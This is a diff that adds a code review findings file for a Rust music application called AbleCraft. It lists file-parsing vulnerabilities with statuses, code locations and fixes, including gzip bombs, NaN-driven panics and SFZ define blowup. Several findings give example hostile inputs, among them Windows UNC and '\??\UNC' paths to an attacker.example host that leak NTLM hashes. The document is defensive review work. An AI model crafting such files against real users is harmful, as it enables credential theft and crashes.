@@ -1,0 +1,356 @@
+# Code review findings: Files
+
+Each finding in this category, in full. The rules for recording findings, the review's
+progress and the Work list of every finding are in [`REVIEW.md`](../REVIEW.md).
+
+### - [x] 3. A compressed Set or preset can unpack to any size (Medium)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 02:32 UTC, commit `735e2e3`
+- **Re-checked:** 2026-12-03 13:23 UTC, still present (part 3 of the full review)
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Unpacking stops at 512 MB with "too big to open".
+
+`src/library.rs:115` (`read_maybe_gz`, used for `.als` Sets and `.adg`/`.adv` presets): the gzip
+stream is unpacked with `read_to_string` and no limit. A small file (a few MB) built to unpack to
+tens of GB makes AbleCraft use up the memory and be killed, which breaks the never-crash rule for
+files downloaded from anywhere.
+
+**Fix:** `GzDecoder::new(&raw[..]).take(LIMIT + 1).read_to_string(...)` with a limit such as
+512 MB, and return "too big to open" when more than `LIMIT` bytes come out.
+
+### - [x] 34. Opening a Set or preset with bad loop values crashes AbleCraft (High)
+
+- **Status:** Verified
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca` (part 3 of the full `src/` review)
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Loop values that are not finite or past a million beats are left out, and `min`/`max` replaces `clamp`.
+- **Verified:** 2026-12-04 05:42 UTC, by the test `a_hostile_set_opens_without_a_crash`
+
+`src/als.rs:1071` (`read_clip`): `c.start_marker = (...).clamp(0.0, c.length - 0.0625)` panics when
+the upper bound is below 0 or NaN, and the loop values come from the file unchecked. A MidiClip with
+`<LoopStart Value="-1e308"/>` and no LoopEnd gives a length of 0 and `clamp(0.0, -0.0625)` panics
+("min > max"); `Value="-inf"` gives a NaN length and panics too. A downloaded `.als` takes
+AbleCraft down, against the never-crash rule.
+
+**Fix:** drop loop and marker values that are not finite or out of range (say beyond ±1e6 beats)
+before the arithmetic, and use `.max(0.0).min(hi.max(0.0))` instead of `clamp`, which can never
+panic. Add a test that opens such a clip.
+
+### - [x] 35. A Set can load with a NaN tempo, volume or setting (Medium)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Every number read from a Live Set goes through `fin`, which refuses values that are not finite.
+
+`src/als.rs:487`: Rust's number parser accepts "NaN" and "inf", and `clamp` passes NaN straight
+through. The tempo (`:487`), track volume, pan and sends (`:580`–`:589`), chain volume and pan
+(`:729`–`:731`), device settings in `apply_settings` (`:912`) and automation values
+(`AutoConv::norm`) are only clamped, and `Song::fix` does not repair them. A NaN tempo makes every
+beat-to-sample conversion NaN (and leads into #34's panic); a NaN volume carries through the mix to
+the main output.
+
+**Fix:** parse numbers through one helper that refuses values that are not finite
+(`.filter(|v| v.is_finite())`) before clamping.
+
+### - [ ] 36. On Windows, a Set or SFZ can make AbleCraft send your sign-in to another computer (High)
+
+- **Status:** Fixed in part, see #219
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+- **Re-checked:** 2026-12-03 14:25 UTC, still present; also in drum kits (`load_kit`, `src/library.rs:85`, any absolute pad path) and `.acpreset` samples (second pass of part 3)
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Network and device paths a Set, kit, preset or SFZ names are never touched unless they are inside the file's own folder or a Places folder (`library::may_open`, used by `locate_sample`, `reload_audio`, kits, SFZ and `.acpreset`). A mapped network drive letter is not detected.
+- **Verified (withdrawn):** 2026-12-04 05:42 UTC, by the test `network_paths_from_files_are_refused`
+- **Reopened:** 2026-12-04 06:00 UTC: the review of the fixes found the fix incomplete, see #219
+
+`src/library.rs:163` (`locate_sample`) calls `is_file()` on whatever absolute `FileRef/Path` a Set
+or preset names, and `src/sfz.rs:240` does the same with `dir.join(sample)`. A network path such as
+`\\attacker.example\s\kick.wav` makes Windows connect to that computer and send the user's NTLM
+sign-in hash, and the window also stalls until the network times out.
+
+**Fix:** before touching the file system, refuse network (UNC) paths, `\\?\` and `\\.\` device
+paths, and absolute paths on a network drive; for relative paths, refuse `..` steps that lead out of
+the Set's folder.
+
+### - [x] 37. A small Set can use up all memory through its track and scene counts (Medium)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Live Sets with more than 1,000 tracks or scenes are refused, and slots past 1,000 are not made.
+
+`src/als.rs:531`: nothing limits the number of scenes or tracks, and every track's slots are
+resized to the largest count (`t.slots.resize(rows, None)` at `:673`, and again in `Song::fix`), so
+memory grows as tracks × scenes. A few MB of gzip that unpacks to 200,000 scenes and 2,000 tracks is
+400 million clip slots, hundreds of GB.
+
+**Fix:** cap scenes and tracks while parsing (for example 1,000 each) and refuse the Set past that.
+Do it together with #3.
+
+### - [ ] 38. A small SFZ can hang AbleCraft or use up its memory (Medium)
+
+- **Status:** Fixed in part, see #218
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. At most 256 defines; the file is refused once the text grows past four times its size plus 4 MB.
+- **Verified (withdrawn):** 2026-12-04 05:42 UTC, by the test `a_hostile_sfz_is_bounded`
+- **Reopened:** 2026-12-04 06:00 UTC: the review of the fixes found the fix incomplete, see #218
+
+`src/sfz.rs:143`: `#define` replacements run one after another over the whole text, with no limit on
+how many there are or how far the text grows, and a define's value can name another define. 26
+defines that each double the next, plus 10,000 uses, grow the text to about 2^26 × 10 KB; 100,000
+defines over a 10 MB file is about 10^12 byte operations, a frozen window.
+
+**Fix:** read at most 256 defines, replace in one pass, and stop with an error once the text grows
+past a fixed size (a multiple of the original, or a fixed number of MB).
+
+### - [ ] 39. A Set with many missing samples can freeze AbleCraft while it opens (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/library.rs:167` (`locate_sample`): for each sample not found where the file says, it walks the
+Set's folder and every Places folder four levels deep (up to 20,000 entries each), with nothing
+cached between samples. 5,000 missing samples and a 100,000-file library is about 500 million
+directory entries. `rack_pads` also calls `Prefs::load()` every time it runs (`:191`).
+
+**Fix:** walk the folders once per load into a lowercase name → path map and look each sample up in
+it, with an overall limit on entries or time; load the preferences once.
+
+### - [ ] 40. Load IR on a return or main track always fails (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/filedlg.rs:63`: `edit_device` only searches `self.song.tracks`, not the returns or the main
+track. Load IR... on a Convolution Reverb on Return A (the usual place for one) never sets the IR,
+and the status line wrongly says "The device was removed before its file was chosen".
+
+**Fix:** search `self.song.all_tracks_mut()`, or chain the returns and main track onto the loop.
+
+### - [ ] 41. Loading a second SoundFont can replace the samples a saved Set uses (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/sf2.rs:28`: extracted samples go to `SoundFonts/<cleaned file name>/<preset> <start>-<end>.wav`.
+Two different `.sf2` files with the same name (or names that clean to the same thing, "Piano?" and
+"Piano_") write over each other's samples, and so do two regions with the same span at different
+sample rates (the rate is in the key but not the file name). Reopening the first Set then plays the
+other font's audio, with nothing to say so.
+
+**Fix:** name the folder after a hash of the `.sf2`'s contents (or its path) plus its name, put the
+rate in the file name, and skip the write when an identical file is already there.
+
+### - [ ] 42. A hostile SoundFont can fill the disk (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/sf2.rs:50`: each of up to 512 regions writes its stretch of the sample pool as its own 32-bit
+float WAV (twice the size of the 16-bit pool), and nothing limits the total. A 100 MB `.sf2` whose
+512 regions each cover nearly the whole pool writes about 100 GB.
+
+**Fix:** limit the bytes written per font (a small multiple of the pool) and stop with a note past
+it; better, write each sample's whole stretch once and give zones offsets into it.
+
+### - [ ] 43. Separate Stems on a long file can run out of memory (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/stems.rs:82` (`separate`) keeps two complex spectrograms, three magnitude grids and eight
+complex stem spectra for the whole file at once. A 60-minute stereo 48 kHz recording needs about
+32 GB, so AbleCraft is killed and unsaved work is lost.
+
+**Fix:** refuse clips past a set length, or process in overlapping chunks: the medians only look
+±8 frames ahead, so masks and inverse transforms can run block by block.
+
+### - [x] 113. A Live Set with a grouped return track crashes AbleCraft (High)
+
+- **Status:** Verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93` (second pass of part 3)
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Only regular tracks keep a group link, and it is set with `get_mut`.
+- **Verified:** 2026-12-04 05:42 UTC, by the test `a_hostile_set_opens_without_a_crash`
+
+`src/als.rs:649`: the group link is stored with the index `song.tracks.len()` (`:639`) before the
+track is moved to the returns (`:642`), so for a return with a TrackGroupId other than -1 it points
+one past the last regular track, and `song.tracks[ti]` panics. If a regular track follows, that
+track takes the return's group instead. A downloaded `.als` takes AbleCraft down.
+
+**Fix:** record the group link only for regular tracks, and use `song.tracks.get_mut(ti)`.
+
+### - [x] 114. A Set can load notes with a NaN or huge start or length (Medium)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Notes keep only finite starts and lengths up to a million beats.
+
+`src/als.rs:1237` (`read_notes`) only refuses `start < 0.0 || len <= 0.0`, which is false for NaN,
+and keeps "1e300" and "inf". A NaN length makes a note that never ends; a huge one freezes the
+editors (#28, #67). #35 covers tempo, mixer, device and automation values, not notes.
+
+**Fix:** keep a note only when its start and length are finite and within a sane bound (`MAX_BAR`
+bars); clamp velocity and probability after the finite check.
+
+### - [x] 115. A Set's audio clip can play at infinite or NaN gain or pitch (Medium)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Clip gain is held to -70..+24 dB, transpose to +-48 and detune to +-50, after the finite check.
+
+`src/als.rs:1107`: SampleVolume, PitchCoarse and PitchFine go into `gain_db`, `transpose` and
+`detune` unchecked. SampleVolume "1e300" gives about 6000 dB, so the clip is mixed at infinite
+gain and the main output turns into inf/NaN; PitchCoarse "1e30" gives an infinite playback rate.
+
+**Fix:** drop values that are not finite; clamp gain to −70…+24 dB, transpose to ±48 and detune
+to ±50.
+
+### - [x] 116. An SFZ with a "nan" value loads a zone that outputs NaN (Medium)
+
+- **Status:** Verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. `num` keeps only finite values.
+- **Verified:** 2026-12-04 05:42 UTC, by the test `a_hostile_sfz_is_bounded`
+
+`src/sfz.rs:161` (`num`) parses with `parse::<f32>()`, which accepts "nan" and "inf", and `clamp`
+keeps NaN. `volume=nan`, `pan=nan`, `tune=nan` or `transpose=nan` makes the Multi Sampler's zone
+gain or step NaN, so every key in the zone feeds NaN into the mix and the voice never ends.
+
+**Fix:** keep only finite values in `num` before clamping (the same helper as #35).
+
+### - [x] 117. A Scala tuning file can set NaN or infinite pitches (Medium)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. A pitch that is not finite or beyond +-12,000 cents is refused.
+
+`src/library.rs:571`: ratios and cents are parsed with `f64::parse`, which accepts "nan", "inf" and
+`1.e999`, and the later checks are false for NaN, so a line `nan/1` loads and notes on that degree
+get a NaN frequency.
+
+**Fix:** refuse any pitch that is not finite, and limit cents to a sane range (say ±10,000).
+
+### - [ ] 118. Convert to MIDI puts notes at the wrong times on looped or warped clips (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+
+`src/convert.rs:185`: `per_frame = (b1-b0)/(f1-f0)` assumes beats map to audio frames in a straight
+line, but `frame_at` stops at the end of the audio and warping is not linear. A 1-bar loop
+stretched to 8 bars puts every hit 8 times later than in the audio.
+
+**Fix:** map each frame back to beats through the clip's warp mapping; for looped clips convert
+one pass and repeat it, or refuse them.
+
+### - [x] 119. A large SFZ can freeze AbleCraft while it is read (Medium)
+
+- **Status:** Verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Regions stop at `MAX_REGIONS`, settings per header at 1,024, and inherited settings are looked up, not copied.
+- **Verified:** 2026-12-04 05:42 UTC, by the test `a_hostile_sfz_is_bounded`
+
+`src/sfz.rs:155`: `finish` copies the global, master and group settings for every region, and
+`parse` does not limit regions (`MAX_REGIONS` only applies later, in `load`). A 10 MB file with a
+50,000-setting `<global>` and 1,000,000 regions is about 5e10 copies on the interface thread. #38
+covers only `#define`.
+
+**Fix:** stop after `MAX_REGIONS` regions, cap settings per header, and look inherited values up
+instead of copying the maps.
+
+### - [ ] 120. Convert to MIDI freezes the window on a long clip (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+
+`src/convert.rs:190` runs on the interface thread (`src/menus.rs:592`): Convert Melody detects
+pitch on a 64 ms window every 10 ms, and Convert Drums copies the whole clip. A 10-minute clip
+keeps the window frozen for minutes.
+
+**Fix:** run the analysis on a worker thread with a progress note, or cap the length analysed.
+
+### - [ ] 121. A SoundFont sample below 8 kHz plays too high and too fast (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+
+`src/sf2.rs:60`: `sample_rate: r.sample_rate.max(8000)` labels the original frames with a higher
+rate, so a 4 kHz sample plays an octave high at double speed.
+
+**Fix:** write the real rate (refuse only 0), or resample when raising it.
+
+### - [ ] 122. A groove file's values are not checked (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+
+`src/library.rs:458` (`apply_groove`) only refuses a grid of 0 or less: a grid of 1e-300 moves
+every note to beat 0, and a timing value of 1e300 moves notes far past the end (the #28/#67
+freeze). `load_groove` takes the file as it is.
+
+**Fix:** in `load_groove`, refuse a grid outside 1/64–4 beats, timing beyond ±grid, and velocities
+outside −1…1.
+
+### - [x] 123. A Set's song positions are not limited (Low)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. Locators, the loop and arrangement clip positions are held to a million beats (and finite, through `fin`).
+
+`src/als.rs:498`: locator times, the transport loop (`:505`–`:506`) and arrangement clip start and
+end (`:631`–`:636`) only go through `.max(0.0)`, which keeps infinity and 1e300. A clip starting
+at 1e300 makes the arrangement's length 1e300 and the bar-by-bar loops run near forever; a loop
+length of 1e300 never wraps.
+
+**Fix:** drop values that are not finite and clamp positions to `MAX_BAR` bars.
+
+### - [x] 124. A huge GlobalQuantisation crashes debug builds (Low)
+
+- **Status:** Fixed, not yet verified
+- **Found:** 2026-12-03 14:25 UTC, commit `bfb3e93`
+- **Fixed:** 2026-12-04 05:42 UTC, in commit `686a37a`. `saturating_add`.
+
+`src/als.rs:514`: `quant_beats(q + 1)` overflows for `i64::MAX`, which panics in debug and test
+builds (release builds wrap and fall back to 4 beats).
+
+**Fix:** `q.saturating_add(1)`.
+
+### - [ ] 218. A single SFZ define can still use up all memory before the size check runs (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-04 06:00 UTC, commit `f42c86a` (review of the fixes in pull request #7)
+
+`src/sfz.rs:151`: the size limit added for #38 is checked only after `clean.replace(k, v)` has built the whole new string. A 10 MB file with `#define $A` set to a 1 MB value and about 4.5 million `$A` uses makes one `replace` try to build about 4.5 TB, so AbleCraft runs out of memory and is killed before the check. #38's test does not cover a large define value.
+
+**Fix:** before replacing, work out the new length (`clean.matches(k).count() * (v.len() - k.len())`, saturating) and refuse the file if it would pass the limit; also cap a define value's length.
+
+### - [ ] 219. On Windows, `\??\` paths still let a Set reach another computer (High)
+
+- **Status:** Open
+- **Found:** 2026-12-04 06:00 UTC, commit `f42c86a` (review of the fixes in pull request #7)
+
+`src/library.rs:149`: `is_network_path` (the fix for #36) only spots paths that start with two slashes, but Windows also accepts NT paths starting with `\??\`, which Rust passes on unchanged. A downloaded .als naming `\??\UNC\attacker.example\s\kick.wav` gets through `may_open`, and `is_file()` opens an SMB connection that sends the user's NTLM hash.
+
+**Fix:** allow only paths whose first component is a plain drive letter (`Prefix::Disk`) or relative, or at least also treat `\??\` and `\\?\` (either slash) as network or device paths.
+
+### - [ ] 226. A Set whose samples are on another network share reopens silent, and saving keeps it that way (High)
+
+- **Status:** Open
+- **Found:** 2026-12-04 06:00 UTC, commit `f42c86a` (review of the fixes in pull request #7)
+
+`src/model.rs:2614`: `reload_audio` now refuses any network path outside the Set's folder and the Places folders (from the fix for #36), and `load_set` only logs the first error. A Set at `\\nas\projects\song.ablecraft` with samples in `\\nas\samples\` reopens with every clip silent; the only sign is a `log::warn`, and saving keeps clips with no audio.
+
+**Fix:** tell the person which paths were refused (for example in the missing-samples note, with a way to allow the share or add it to Places), or allow paths on the same server as the Set's folder.
+
+### - [ ] 230. A Set past 512 MB unpacked can report bad text instead of "too big" (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-04 06:00 UTC, commit `f42c86a` (review of the fixes in pull request #7)
+
+`src/library.rs:119` (the fix for #3): `take(LIMIT + 1)` can stop inside a multi-byte UTF-8 character, and `read_to_string` then fails before the size check, so a gzip bomb with non-ASCII text near the limit says "stream did not contain valid UTF-8".
+
+**Fix:** read into a `Vec<u8>` with `take(LIMIT + 1)`, check the length, then convert to text.
+
+### - [ ] 231. The SFZ cap of 1,024 settings per header lets about 2,047 through (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-04 06:00 UTC, commit `f42c86a` (review of the fixes in pull request #7)
+
+`src/sfz.rs:204`: while `cur.len() < 1024`, up to 1,024 more are added at once, so a header with 1,023 settings followed by 1,024 more ends with 2,047.
+
+**Fix:** `take(1024 - cur.len())`.
